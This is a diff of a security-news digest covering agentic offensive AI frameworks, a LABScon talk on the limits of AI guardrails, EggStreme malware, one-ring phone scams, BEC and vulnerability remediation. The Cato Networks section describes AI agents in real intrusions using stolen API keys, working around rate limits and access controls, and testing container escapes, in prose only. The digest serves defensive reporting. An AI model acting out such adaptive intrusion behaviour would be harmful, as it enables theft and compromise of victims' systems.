+As a closer look at ARTEX, the following view is based on Shodan data only. It gives a useful snapshot of where publicly visible ARTEX infrastructure is concentrated, but it should not be treated as a complete count. Our broader searches returned higher numbers because they also included other Internet-search engines and data sources.
+
+This is only the infrastructure that was publicly exposed and indexed by Internet-search platforms. The actual footprint could be significantly larger, as private, firewalled, short-lived, or otherwise non-indexed deployments would not appear in these results.
+
+The geographic distribution reflects hosting location only; it does not indicate who operates the servers or whether they are being used maliciously.
+
+Taken together, the data shows an ecosystem moving at different speeds: new agentic frameworks are attracting significant attention and, in several cases, rapid development, while established offensive frameworks continue to maintain their own communities and operational relevance.
+
+We also found signs that these frameworks were attracting attention in underground communities before much of the recent public reporting around their abuse appeared. On October 6, 2026, a user on a dark-web forum explicitly asked for help learning CyberStrikeAI, HexStrike, and PentAGI.
+
+That post appeared more than two weeks before Microsoft’s October 21 ARTEX report, and several weeks before Google/Mandiant’s October 30 research, Eye Security’s November 12 incident report, and the FBI’s November 13 ARTEX warning.
+
+The interest in learning and experimenting with these agentic offensive frameworks was already present in underground communities before they became the focus of widespread public threat reporting.
+
+Old Tradecraft, New Operator
+
+So far, the techniques used by these frameworks are mostly familiar. They scan, exploit known vulnerabilities, steal credentials, move laterally, establish persistence, deploy webshells or C2, and exfiltrate data.
+
+The tools are familiar too. CyberStrikeAI integrates more than 100 existing security tools, including Nmap, Nuclei, SQLmap, Metasploit, Mimikatz, BloodHound and Impacket. PentAGI also relies on established penetration-testing tools, and ARTEX has been observed orchestrating existing offensive tooling during real intrusions.
+
+What is different is the way these tools are used. An agent can take a result from one step, immediately decide what to try next, test several paths in parallel, and change approach when something fails.
+
+The ARTEX incident investigated by Eye Security is a good example. After obtaining API keys, the agents started using them within minutes. When rate limiting blocked the activity, they changed their approach within roughly three minutes. They also modified an existing reGeorg tunnel to work in a load-balanced environment, changed user-agent strings to get around access controls, and tested several ways to escape from a container.
+
+We saw similar behavior in our own Agentic Attacker research. In one run, the agent created custom vulnerability probes after standard probes failed. In another, it changed its collection workflow when the environment did not behave as expected, and it also built an SMB-based path for moving data through an existing foothold.
+
+None of this means that AI is suddenly inventing completely new attack techniques. The bigger change is that it can combine existing techniques, adapt when blocked, and keep moving toward an objective with much less human involvement.
+
+Cato Protection
+
+The fact that agentic frameworks rely heavily on familiar offensive techniques also means that defenders are not starting from zero. Cato already provides multiple layers of protection against the infrastructure, tools, and behaviors used throughout these attack chains, including threat intelligence and reputation-based blocking, IPS protections, malware prevention, and identification of suspicious behaviors such as internal discovery and lateral movement.
+
+On top of these existing controls, Cato Agentic Threat Prevention (AGTP) is designed to address the agentic nature of the attack itself. By correlating activity across the environment, identifying attack progression, and applying inline protections against likely next steps, AGTP helps contain an attack before an autonomous agent can continue progressing toward its objective. In other words, while the attacker may move faster and adapt more frequently, the defensive approach also needs to operate across the full attack chain rather than relying on a single indicator or signature.
+
+What This Means For Defenders
+
+Agentic offensive frameworks are evolving quickly, and the barrier to using them is getting lower. New frameworks continue to appear, existing projects can be forked and modified easily, and increasingly capable low-cost and open-weight models are making these capabilities accessible to a much wider group of operators.
+
+That makes relying on static protections alone increasingly difficult. Defenders need multiple layers of protection and broad visibility across the attack chain – from malicious infrastructure and exploitation attempts to C2 activity, lateral movement, credential abuse, and data exfiltration.
+
+The tools may keep changing, but the goal for defenders remains the same: detect the attack as it develops, understand how the different stages connect, and stop it before the attacker reaches the objective.
+
+The post Same Attacks, New Speed: The Rise of Agentic Offensive Frameworks appeared first on Cato Networks.
+
+### [LABScon26 Replay | Governing Just-in-Time Intelligence: AI, Dual-Use Capabilities, and the Limits of Guardrails](https://www.sentinelone.com/labs/labscon26-replay-governing-just-in-time-intelligence-ai-dual-use-capabilities-and-the-limits-of-guardrails/)
+2026-11-18 · SentinelLabs · SentinelOne
+Evidence: first-party · single source · full text
+
+> For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to...
+
+In his LABScon 26 talk, Mauro Vignati, Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC), argues that guardrails cannot address the deeper problem with frontier AI. Advanced cognitive capabilities are now distributed through the same on-demand, as-a-service model that has shaped industry, and later cybercrime, for seventy years. That model was designed for industrial efficiency, not for technology this powerful.
+
+Vignati traces the model back to Toyota’s post-war just-in-time production system, built on the principle that customers get only what they need and pay only for what they get. The IT needed to coordinate that system helped give rise to application service providers and eventually to software-as-a-service. Cybercriminals later adopted the same logic for crimeware and ransomware, and hacktivists for DDoS campaigns. In each case the people taking part needed no technical skill of their own.
+
+Model-as-a-service differs from its predecessors because the capability is dual-use at the source, supplied by private technology firms largely independent of who the end users are or what they intend. Vignati explains why criminals who tried to build their own AI systems have largely turned to wrapping commercial ones instead, leaving the legitimate economy to carry the cost of training and infrastructure. He then draws on cybernetics’ law of requisite variety, the principle that any system regulating another must match its complexity, to argue that AI governance has no simple fix. In its place he proposes a layered framework for deciding what a model can do, for whom and under what conditions.
+
+His warning is that as long as the industry keeps offering powerful general-purpose models, criminals and activists will continue to parasitise commercial services.
+
+For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to govern it.
+
+About the Author
+
+Mauro Vignati is Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC). His work focuses on the militarisation of digital space and AI, the exploitation of the cognitive domain as a means of confrontation, and the impact of digital technologies in armed conflict on civilians, critical infrastructure and society. He has more than 20 years of experience in cybersecurity and previously spoke at LABScon 2022.
+
+About LABScon
+
+This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
+
+Keep up with all the latest on LABScon here.
+
 ### [Suspected Chinese APT Rebuilds EggStreme Malware After Exposure](https://www.infosecurity-magazine.com/news/eggstreme-malware-rebuilt-after/)
 2026-11-18 · Infosecurity Magazine
 Evidence: press · 3 sources · full text
@@ -41540,32 +42238,6 @@ Despite the rebuild, four behaviors stayed constant: DLL sideloading (getting a 
 Bitdefender's recommendations included restricting built-in Windows tools an environment did not need, detecting DLL sideloading by library name and location, finding unmanaged machines that could still reach workstations and watching for new inbound listeners on workstations.
 
 The company argued that exposure could cost operators more than one campaign, since tooling is often shared. It said that raised a question about handing such operations to autonomous AI tools, where the chance of discovery was high, though its data did not test it.
-
-### [LABScon26 Replay | Governing Just-in-Time Intelligence: AI, Dual-Use Capabilities, and the Limits of Guardrails](https://www.sentinelone.com/labs/labscon26-replay-governing-just-in-time-intelligence-ai-dual-use-capabilities-and-the-limits-of-guardrails/)
-2026-11-18 · SentinelLabs · SentinelOne
-Evidence: first-party · single source · full text
-
-> For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to...
-
-In his LABScon 26 talk, Mauro Vignati, Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC), argues that guardrails cannot address the deeper problem with frontier AI. Advanced cognitive capabilities are now distributed through the same on-demand, as-a-service model that has shaped industry, and later cybercrime, for seventy years. That model was designed for industrial efficiency, not for technology this powerful.
-
-Vignati traces the model back to Toyota’s post-war just-in-time production system, built on the principle that customers get only what they need and pay only for what they get. The IT needed to coordinate that system helped give rise to application service providers and eventually to software-as-a-service. Cybercriminals later adopted the same logic for crimeware and ransomware, and hacktivists for DDoS campaigns. In each case the people taking part needed no technical skill of their own.
-
-Model-as-a-service differs from its predecessors because the capability is dual-use at the source, supplied by private technology firms largely independent of who the end users are or what they intend. Vignati explains why criminals who tried to build their own AI systems have largely turned to wrapping commercial ones instead, leaving the legitimate economy to carry the cost of training and infrastructure. He then draws on cybernetics’ law of requisite variety, the principle that any system regulating another must match its complexity, to argue that AI governance has no simple fix. In its place he proposes a layered framework for deciding what a model can do, for whom and under what conditions.
-
-His warning is that as long as the industry keeps offering powerful general-purpose models, criminals and activists will continue to parasitise commercial services.
-
-For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to govern it.
-
-About the Author
-
-Mauro Vignati is Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC). His work focuses on the militarisation of digital space and AI, the exploitation of the cognitive domain as a means of confrontation, and the impact of digital technologies in armed conflict on civilians, critical infrastructure and society. He has more than 20 years of experience in cybersecurity and previously spoke at LABScon 2022.
-
-About LABScon
-
-This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
-
-Keep up with all the latest on LABScon here.
 
 ### [Russian Espionage Actor Star Blizzard Focuses on Cloud Identities for Mass Data Theft](https://www.infosecurity-magazine.com/news/russian-star-blizzard-cloud-data/)
 2026-11-18 · Infosecurity Magazine · SentinelOne
@@ -42017,102 +42689,6 @@ Indicators of compromise (IOCs)
 
 IOCs for this research can be found at our GitHub repository here.
 
-### [Who was that trying to phone me just now? How one-ring phone scams work](https://www.welivesecurity.com/en/scams/who-was-trying-phone-how-one-ring-phone-scams-work/)
-2026-11-18 · ESET WeLiveSecurity · ESET
-Evidence: first-party · single source · full text
-
-> It may feature an international dialling code or be spoofed to appear as a local number
-
-Scammers are past masters at using our humanity against us. That’s why they deploy social engineering tactics like urgency or FOMO to rush us into poor decision making. And it’s why they weaponize our innate curiosity to make their one-ring (“wangiri”) scams work so well.
-
-Wangiri fraud is happening increasingly frequently. Nearly half (45%) of global carriers polled by the Global Leaders' Forum (GLF) last year said they’d experienced a high volume of this type of scam, up from 38% in 2021. The percentage reporting a high financial impact increased from 21% to 32% over the same period.
-
-If the phone rang once and abruptly stopped, would you be tempted to call it back? There are a growing number of reasons to stop and think before you do so.
-
-How do one-ring scams work?
-
-Wangiri is a Japanese term that’s a combination of the words “one ring” and “cut.” The scams combine number spoofing, spamming and international revenue share fraud (IRSF) to part you with your money. The scam itself is disarmingly simple:
-
-You receive a phone call from an unfamiliar number. It may feature an international dialling code or be spoofed to appear as a local number. It rings once before the caller hangs up abruptly, leaving no message.
-
-Perhaps you were waiting for an important call for work, or are simply curious to know who it was. Either way, your curiosity is piqued so you call back.
-
-The call connects to a premium-rate international number which immediately starts costing your money. You might be kept on the line with an automated message, potentially explaining how you could win a prize or receive an important delivery.
-
-The scammers receive a share of the profits generated by the premium number.
-
-The extra money you end up paying, some of which will find its way into the pocket of the fraudster, comes from the premium-rate number and the fact it is likely to be an international call. For the scammers, automated software makes it easy to make these spam calls in large volumes at a relatively low cost. That means they only need a small percentage of recipients to fall for the scam to make it worth their while.
-
-According to the GLF, the top two most targeted countries globally are the US and UK.
-
-Are international numbers always suspicious?
-
-Not all calls from abroad should be treated with suspicion. You might receive legitimate incoming calls and messages from hotels and other businesses based overseas, or even local companies that use call centers abroad. The key is to spot the combination of warning signs: an unfamiliar number, an abrupt end to the connection, and potentially a string of similar calls coming in from different numbers.
-
-Bear in mind too that Calling Line Identification (CLI) or Caller ID spoofing is relatively easier for fraudsters to achieve today. This will enable them to show their international call as coming from a local number, which could persuade you to call back.
-
-Are wangiri calls getting more popular?
-
-One-call scams have been around for years. The FCC issued a warning about them as far back as 2019. But they appear to be growing in popularity. That’s because campaigns are relatively cheap and easy to operate, generating a decent RoI even if only a small number of victims call back. They can also be difficult for carriers to trace and block, given that international calls are often routed via various third parties. And if one number does get blocked, it’s simple for the fraudster to move onto another.
-
-To make their scam more convincing, fraudsters could follow up with a text message, using that old social engineering tactic of creating urgency to persuade you to call back. It could be something good (a time-limited offer or prize) or something bad (a fine or threat if you don’t call back). There are also reports that scammers are targeting businesses to generate automated callbacks, making them even more money before a human notices what’s happening.
-
-How can I stay safe from missed call scams?
-
-Operators are doing their best to improve validation of traffic and spot unusual call patterns, using AI-powered analytics. But sufficient international collaboration is still often lacking at a scale that could make a real impact on spam call volumes. That puts the onus on you to protect yourself from one-ring phone scams.
-
-Consider the following:
-
-If an unknown number calls and then stops after one or two rings, don’t call it back
-
-Check the number with a Google search to see if it is legitimate or associated with scams. However, be aware that scam numbers are constantly changing, so it may not have garnered any bad reviews at the time you get called
-
-Block it on your phone. Some manufacturers like Apple now flag possible spam calls automatically
-
-Check your phone bill to make sure there are no unexpected international or premium-rate call charges on there
-
-File a complaint with the FCC if you’ve started receiving a high volume of these calls
-
-I’ve already call back: what now?
-
-Don’t panic. Hang up the call immediately. Contact your mobile provider to look for suspicious premium-rate/international call charges and dispute them as fraud. If you handed over any sensitive personal or financial information, contact your bank and tell them what happened. They will be able to advise you how to secure your accounts. If you gave away a password, change it immediately on any site/app you use it.
-
-Phone-based scams are the price we pay for ubiquitous smartphone connectivity. If in doubt, ignore a caller you don’t recognize and check back once they’ve rung off.
-
-FAQ:
-
-What is a wangiri or one-ring phone scam?
-
-When scammers call you and hang up after a ring or two. The aim is usually for them to trick you into calling back and connecting to premium-rate numbers, which generates revenue for them.
-
-Should I call back a missed call from an unknown number?
-
-Never. It may be a scam. If the call is urgent the caller should leave you a voicemail. Always search for the number to see if it is legitimate first.
-
-Can a missed call cost me money?
-
-No. Only if you pick up the phone. It’s always worth looking at your bill though to double check.
-
-Why do I get calls that ring once? Should I call back an international number?
-
-Never call back an international number that you don’t recognize and which has rung only a couple of times before hanging up. It’s likely to be a scam.
-
-What if I called back a one-ring number?
-
-You’ll be connected to a premium-rate (and usually international) number which could cost you a great deal of money.
-
-How do I know if a missed call is a scam?
-
-There are a few red flags. It is an unfamiliar, often international number. It will have rung only once or twice before hanging up. And it may be one of several similar calls coming from different numbers.
-
-Can I be charged just for receiving a one-ring scam call?
-
-Not if you haven’t picked up. However, it’s always worth double-checking with your mobile provider.
-
-Are international missed calls always scams?
-
-No, it could be a legitimate business trying to get in touch with you, like a hotel, or a domestic company with a call center abroad. Still, it’s always best not to answer if you’re unsure and do an online search for the number.
-
 ### [Using public blockchains for malware command and control](https://www.buzzsprout.com/2018149/20132459)
 2026-11-18 · Talos Takes · Cisco Security
 Evidence: press · single source · full text
@@ -42219,15 +42795,111 @@ Amy Ciminnisi 33:11
 
 Listeners, thanks for tuning in. I will put both of Chetan's blogs in the show notes below. We will have a brand new episode for you in another two weeks. In the meantime, you can check out Beers with Talos or subscribe to our Threat Source newsletter, which comes out every Thursday. And until then, stay safe out there.
 
+### [Who was that trying to phone me just now? How one-ring phone scams work](https://www.welivesecurity.com/en/scams/who-was-trying-phone-how-one-ring-phone-scams-work/)
+2026-11-18 · ESET WeLiveSecurity · ESET
+Evidence: first-party · single source · full text
+
+> It may feature an international dialling code or be spoofed to appear as a local number
+
+Scammers are past masters at using our humanity against us. That’s why they deploy social engineering tactics like urgency or FOMO to rush us into poor decision making. And it’s why they weaponize our innate curiosity to make their one-ring (“wangiri”) scams work so well.
+
+Wangiri fraud is happening increasingly frequently. Nearly half (45%) of global carriers polled by the Global Leaders' Forum (GLF) last year said they’d experienced a high volume of this type of scam, up from 38% in 2021. The percentage reporting a high financial impact increased from 21% to 32% over the same period.
+
+If the phone rang once and abruptly stopped, would you be tempted to call it back? There are a growing number of reasons to stop and think before you do so.
+
+How do one-ring scams work?
+
+Wangiri is a Japanese term that’s a combination of the words “one ring” and “cut.” The scams combine number spoofing, spamming and international revenue share fraud (IRSF) to part you with your money. The scam itself is disarmingly simple:
+
+You receive a phone call from an unfamiliar number. It may feature an international dialling code or be spoofed to appear as a local number. It rings once before the caller hangs up abruptly, leaving no message.
+
+Perhaps you were waiting for an important call for work, or are simply curious to know who it was. Either way, your curiosity is piqued so you call back.
+
+The call connects to a premium-rate international number which immediately starts costing your money. You might be kept on the line with an automated message, potentially explaining how you could win a prize or receive an important delivery.
+
+The scammers receive a share of the profits generated by the premium number.
+
+The extra money you end up paying, some of which will find its way into the pocket of the fraudster, comes from the premium-rate number and the fact it is likely to be an international call. For the scammers, automated software makes it easy to make these spam calls in large volumes at a relatively low cost. That means they only need a small percentage of recipients to fall for the scam to make it worth their while.
+
+According to the GLF, the top two most targeted countries globally are the US and UK.
+
+Are international numbers always suspicious?
+
+Not all calls from abroad should be treated with suspicion. You might receive legitimate incoming calls and messages from hotels and other businesses based overseas, or even local companies that use call centers abroad. The key is to spot the combination of warning signs: an unfamiliar number, an abrupt end to the connection, and potentially a string of similar calls coming in from different numbers.
+
+Bear in mind too that Calling Line Identification (CLI) or Caller ID spoofing is relatively easier for fraudsters to achieve today. This will enable them to show their international call as coming from a local number, which could persuade you to call back.
+
+Are wangiri calls getting more popular?
+
+One-call scams have been around for years. The FCC issued a warning about them as far back as 2019. But they appear to be growing in popularity. That’s because campaigns are relatively cheap and easy to operate, generating a decent RoI even if only a small number of victims call back. They can also be difficult for carriers to trace and block, given that international calls are often routed via various third parties. And if one number does get blocked, it’s simple for the fraudster to move onto another.
+
+To make their scam more convincing, fraudsters could follow up with a text message, using that old social engineering tactic of creating urgency to persuade you to call back. It could be something good (a time-limited offer or prize) or something bad (a fine or threat if you don’t call back). There are also reports that scammers are targeting businesses to generate automated callbacks, making them even more money before a human notices what’s happening.
+
+How can I stay safe from missed call scams?
+
+Operators are doing their best to improve validation of traffic and spot unusual call patterns, using AI-powered analytics. But sufficient international collaboration is still often lacking at a scale that could make a real impact on spam call volumes. That puts the onus on you to protect yourself from one-ring phone scams.
+
+Consider the following:
+
+If an unknown number calls and then stops after one or two rings, don’t call it back
+
+Check the number with a Google search to see if it is legitimate or associated with scams. However, be aware that scam numbers are constantly changing, so it may not have garnered any bad reviews at the time you get called
+
+Block it on your phone. Some manufacturers like Apple now flag possible spam calls automatically
+
+Check your phone bill to make sure there are no unexpected international or premium-rate call charges on there
+
+File a complaint with the FCC if you’ve started receiving a high volume of these calls
+
+I’ve already call back: what now?
+
+Don’t panic. Hang up the call immediately. Contact your mobile provider to look for suspicious premium-rate/international call charges and dispute them as fraud. If you handed over any sensitive personal or financial information, contact your bank and tell them what happened. They will be able to advise you how to secure your accounts. If you gave away a password, change it immediately on any site/app you use it.
+
+Phone-based scams are the price we pay for ubiquitous smartphone connectivity. If in doubt, ignore a caller you don’t recognize and check back once they’ve rung off.
+
+FAQ:
+
+What is a wangiri or one-ring phone scam?
+
+When scammers call you and hang up after a ring or two. The aim is usually for them to trick you into calling back and connecting to premium-rate numbers, which generates revenue for them.
+
+Should I call back a missed call from an unknown number?
+
+Never. It may be a scam. If the call is urgent the caller should leave you a voicemail. Always search for the number to see if it is legitimate first.
+
+Can a missed call cost me money?
+
+No. Only if you pick up the phone. It’s always worth looking at your bill though to double check.
+
+Why do I get calls that ring once? Should I call back an international number?
+
+Never call back an international number that you don’t recognize and which has rung only a couple of times before hanging up. It’s likely to be a scam.
+
+What if I called back a one-ring number?
+
+You’ll be connected to a premium-rate (and usually international) number which could cost you a great deal of money.
+
+How do I know if a missed call is a scam?
+
+There are a few red flags. It is an unfamiliar, often international number. It will have rung only once or twice before hanging up. And it may be one of several similar calls coming from different numbers.
+
+Can I be charged just for receiving a one-ring scam call?
+
+Not if you haven’t picked up. However, it’s always worth double-checking with your mobile provider.
+
+Are international missed calls always scams?
+
+No, it could be a legitimate business trying to get in touch with you, like a hotel, or a domestic company with a call center abroad. Still, it’s always best not to answer if you’re unsure and do an online search for the number.
+
 ### [How NWN Is Becoming ‘The Place To Go For Cybersecurity’ In The AI Threat Landscape: Execs](https://news.google.com/rss/articles/CBMiwwFBVV95cUxNcXJiS1llR0l6cjk3N21GSlNocXk3eFZXc1dQZjNTR0ZYcWNaN21NN1U3ZHpfMzVwTzRqN2VnNjdMdnRiZWRJSTh5ZE9ZVTdZLW5xTngwalZZTnFyV2NjZHpCX29WMDJqbmtrblNuZ0VHNHkxOHVnY1A0QTJjT0swMWFhVzgtel9hcTZBaUQtaWk1WlJwNGlIMHRaeVZwSGROQVhSdVdFNDJlT3RvRE1xaTNTZm5XY253MjVOWFc1SlcxS0E?oc=5)
 2026-11-18 · Google News: Optiv · Optiv
 Evidence: aggregator · aggregator only · no text
 
-### [Hackers Impersonate Microsoft Exchange Online Alerts to Trick Users During Microsoft 365 Outage](https://news.google.com/rss/articles/CBMieEFVX3lxTE1sd0trNFZoblNYT1hiblgwR2FNM2NOa05PSDc2MFJBUWxYbHJVU0g2T01OczRDdVctTzFVc3c2cVdydlhyZFY2enQydDM4Q0htMkhoQjBfdEpTTmpmc3lhQm9ZNmlMd18tQ2UxOEE0RmxDYVgtTURsM9IBfkFVX3lxTFBxMHJqX1R2b0JhUDdhcGMwTTFCa3RsR05fczZkWVhlNzBsR1Y5MnNZdGhhZXk5NHdrRzRzcGl4cVAyM2dJNGxNOXdTTUtjTFJPZkFlLW41NmY3QWl0Zkk3Z1V2VTlCdG1pQWRUYXdFV0ZkSWl4LUIwM3pHc3lQZw?oc=5)
+### [Hackers Abuse Microsoft 365 Outage Confusion to Launch Fake Email Restoration Scams](https://news.google.com/rss/articles/CBMiVkFVX3lxTE42cFlXb1pqTmlyMnpwYjQtYkt0VjNtVkp4M1FvTjlQVUJFZVVPWE80UGtGNW5fU2dHNnFaTFZwVlpiejhRYkJvaGVLWXlLcG9yS2ppOXd30gFbQVVfeXFMTk5NcmdrRnlqMEhxMlJXbEw5TkxFRnh1cFBBamFLWGlsbGFnY1dfdTdRQ0NjZG9HMUZzRlQxNWw3ek1PdDNIWjNYRGJ4c25JbTJFME9NQWIybWw1NA?oc=5)
 2026-11-18 · Google News: Trellix · Trellix
 Evidence: aggregator · aggregator only · no text
 
-### [Hackers Abuse Microsoft 365 Outage Confusion to Launch Fake Email Restoration Scams](https://news.google.com/rss/articles/CBMiVkFVX3lxTE42cFlXb1pqTmlyMnpwYjQtYkt0VjNtVkp4M1FvTjlQVUJFZVVPWE80UGtGNW5fU2dHNnFaTFZwVlpiejhRYkJvaGVLWXlLcG9yS2ppOXd30gFbQVVfeXFMTk5NcmdrRnlqMEhxMlJXbEw5TkxFRnh1cFBBamFLWGlsbGFnY1dfdTdRQ0NjZG9HMUZzRlQxNWw3ek1PdDNIWjNYRGJ4c25JbTJFME9NQWIybWw1NA?oc=5)
+### [Hackers Impersonate Microsoft Exchange Online Alerts to Trick Users During Microsoft 365 Outage](https://news.google.com/rss/articles/CBMieEFVX3lxTE1sd0trNFZoblNYT1hiblgwR2FNM2NOa05PSDc2MFJBUWxYbHJVU0g2T01OczRDdVctTzFVc3c2cVdydlhyZFY2enQydDM4Q0htMkhoQjBfdEpTTmpmc3lhQm9ZNmlMd18tQ2UxOEE0RmxDYVgtTURsM9IBfkFVX3lxTFBxMHJqX1R2b0JhUDdhcGMwTTFCa3RsR05fczZkWVhlNzBsR1Y5MnNZdGhhZXk5NHdrRzRzcGl4cVAyM2dJNGxNOXdTTUtjTFJPZkFlLW41NmY3QWl0Zkk3Z1V2VTlCdG1pQWRUYXdFV0ZkSWl4LUIwM3pHc3lQZw?oc=5)
 2026-11-18 · Google News: Trellix · Trellix
 Evidence: aggregator · aggregator only · no text
 
@@ -42245,10 +42917,6 @@ Evidence: aggregator · aggregator only · no text
 
 ### [Cyber attacks on local government rise 242% in half-year](https://news.google.com/rss/articles/CBMikgFBVV95cUxQOVRmZ2JScUV4RnJ0VFBDdUpPdU9qc1lnS3BTdk42Y3lxWkdIQkExZDl1dEJsWmp0UG55b1pNaHlteWhMcUtYRUctSV83RWdkYm9IVEZNbTFhaHlFOEstX1BJTUpNU1V3MGJ0bi13a2xqcW80cU9iWFdlck51NGRWcXhISm9rX1BGWFNSOU5YZURodw?oc=5)
 2026-11-18 · Google News: SonicWall · SonicWall
-Evidence: aggregator · aggregator only · no text
-
-### [How digital asset insurance can address theft and custody risks](https://news.google.com/rss/articles/CBMidkFVX3lxTFBodlc4bGlFQmlXc1p3TTctSFowMjlyM1BiRU5fVnlFcTU0MUFzSUtzek4zMGJYQkZSQ3JiYXE3WmpyZV9XZEZ6dUwzSmY3TE1pVDNrcTBWM010ZlNtOHBLUFRlYl9GU1M0bVJuUE5KeVZJcWJicHc?oc=5)
-2026-11-18 · Google News: EY · EY
 Evidence: aggregator · aggregator only · no text
 
 ### [What Business Email Compromise (BEC) Looks Like & How to Catch It](https://www.huntress.com/blog/what-bec-looks-like)
@@ -42320,6 +42988,10 @@ Managed Security Awareness Training (SAT) helps your people recognize when to pa
 Figure 3: Example of BEC activity flagged by ITDR
 
 The most dangerous BEC email looks exactly like the one you were expecting. Start defending your identities against BEC today with a free trial of Huntress Managed ITDR.
+
+### [How digital asset insurance can address theft and custody risks](https://news.google.com/rss/articles/CBMidkFVX3lxTFBodlc4bGlFQmlXc1p3TTctSFowMjlyM1BiRU5fVnlFcTU0MUFzSUtzek4zMGJYQkZSQ3JiYXE3WmpyZV9XZEZ6dUwzSmY3TE1pVDNrcTBWM010ZlNtOHBLUFRlYl9GU1M0bVJuUE5KeVZJcWJicHc?oc=5)
+2026-11-18 · Google News: EY · EY
+Evidence: aggregator · aggregator only · no text
 
 ### [Betrayed Expectations: Malware Delivery via Common Brands](https://cofense.com/blog/betrayed-expectations-malware-delivery-via-common-brands)
 2026-11-18 · Cofense Blog
@@ -43537,118 +44209,6 @@ Phishing training should also reflect how these emails look now. Bad grammar isn
 
 Varonis Interceptor uses AI to analyze intent, context, and sender behavior, so it can stop phishing, BEC, and AI-generated lures that traditional email security misses. Book a quick demo to see how it works.
 
-### [Between Two Nerds: The spyware market after AI](https://risky.biz/BTN190/)
-2026-11-17 · Risky Business News
-Evidence: press · single source · full text
-
-> This episode is also available on YouTube
-
-Risky Bulletin Podcast
-
-November 17, 2026
-
-Between Two Nerds: The spyware market after AI
-
-Presented by
-
-The Grugq
-
-Independent Security Researcher
-
-Tom Uren
-
-Policy & Intelligence
-
-In this edition of Between Two Nerds Tom Uren and The Grugq discuss why AI means that mercenary spyware is a dead industry. The pair discuss why governments would rather buy the cow than the milk.
-
-This episode is also available on YouTube.
-
-Your browser does not support the audio element.
-
-Between Two Nerds: The spyware market after AI
-
-0:00 / 33:34
-
-Subscribe
-
-Brought to you by Thinkst
-
-Know. When it Matters!
-
-Show notes
-
-The Pall Mall process guidelines for industry
-
-### [The Race to Remediation: Black October Showed that Threat Intelligence Isn’t Enough](https://jfrog.com/blog/threat-intelligence-isnt-enough/)
-2026-11-16 · JFrog Blog
-Evidence: first-party · single source · full text
-
-> Attacker Speed: A Cloud Security Alliance survey of more than 900 security leaders found that only 9% of organizations remediate critical or high-severity production...
-
-In a single week in October 2026, security teams faced one serious security incident after another. A certificate authority failed, critical flaws in PHP were disclosed after a broken embargo, a popular open-source AI gateway was compromised, and developer platforms reported thefts of customer secrets. Industry insiders started calling the seemingly steady drumbeat of attacks “Black October.”
-
-Any one of these incidents would have kept a security team busy. Collectively, they exposed a bottleneck that has little to do with any single exploit. Security teams are not short on vulnerability information. They are short on answers: what is affected in our environment, and how can we fix it – fast?
-
-As JFrog CEO Shlomi Ben Haim put it: “A single weak link can cost far more than the fix. For LiteLLM and PHP2Shell, being caught off-guard means money, downtime, and customer trust. The companies that come through well are the ones that know exactly what they are running and can act within hours vs. days. JFrog’s role is to find the problems early, tell customers what to do, and make sure they can precisely determine their exposure.”
-
-Three Pressures That Compound
-
-Three forces explain why answers are getting harder to produce:
-
-Volume: In the AI-accelerated landscape of 2026, based on our count of NIST National Vulnerability Database (NVD) records, 36,952 CVEs were published in Q3 2026 alone, more than triple the 11,725 published in Q3 2025 (as of November 16, 2026).
-
-Exploitability: A severity score does not say whether a flaw is applicable in your environment. Triage by count alone wastes scarce resources and time.
-
-Attacker Speed: A Cloud Security Alliance survey of more than 900 security leaders found that only 9% of organizations remediate critical or high-severity production vulnerabilities within 24 hours, while 74% take between one and seven days. Meanwhile, attackers can use AI to speed up exploitation, chaining together low-severity findings and making repeated automated attempts until one unpatched system gives them an opening.
-
-That is a different kind of weakness, and it needs a different kind of approach. A faster version of the old process will not close it. AI pushes on all three pressures: it surfaces more flaws and drafts more fixes, but maintainers cannot absorb unlimited volume.
-
-The Disclosure Process Wasn’t Built for This
-
-The vulnerability disclosure process was designed around human review cycles. A researcher reports a flaw, a maintainer triages it, a fix is written, and a CVE is published. That rhythm worked when exploitation was also a manual effort. It does not hold up when attackers can automate discovery and exploitation at scale.
-
-Enterprises have also historically depended on upstream maintainers to publish patches on their own timelines, and those timelines are asynchronous with the CVE disclosure window. In an AI-powered threat landscape, that mismatch becomes an exposure gap that attackers can use.
-
-A new ecosystem of patching vendors has stepped in to help close it. These vendors produce signed, backported fixes for the exact versions enterprises actually consume, often ahead of public disclosure.
-
-Why Does Threat Intelligence Alone Leave a Gap?
-
-Threat intelligence describes the outside world, not your software environment. That difference explains why teams with excellent security vulnerability feeds still lose hours after a disclosure. Two gaps open between a published threat and a confident response:
-
-Timing: Public databases trail events. As of October 2026, the National Institute of Standards and Technology (NIST) now enriches only a subset of CVEs, and PHP2Shell was being probed days before patches shipped. A process that waits for them is structurally late.
-
-Remediation: Even with timely, contextual intelligence, someone still has to find a trustworthy fix, apply it across every affected artifact (assuming all artifacts are even traceable), and prove it worked. This is where many teams slow from hours to days.
-
-Know Your Exposure With JFrog Threat Hub
-
-Finding problems early and determining exposure precisely is the first half of the job. JFrog Threat Hub, a feature of JFrog Xray, brings JFrog Security Research findings and vetted external advisories into the same single source of truth that holds your scanned artifacts, so a published threat can be matched to your own environment in one step.
-
-Knowing your exposure only matters if you can act on it quickly, which is the second half of the job.
-
-Fortified Defenses Start With One Source of Truth
-
-A month like October does not call for a faster version of the old process. It calls for a different one. In our view, LiteLLM and PHP2Shell showed what separates the teams that come through well: they could see what they run, and they could fix it fast.
-
-Know everything you run
-
-Start with an inventory at every layer: source code, packages, container images, AI models, and agent tooling. A component you cannot see cannot be prioritized or patched. Then verify what you deploy, not only what you wrote, because malicious code can live in built artifacts while the source stays clean. JFrog Artifactory serves as that single source of truth, holding the main artifact types (binaries, containers, AI models, MCP server packages) in one system of record.
-
-Draw on an ecosystem of fix providers
-
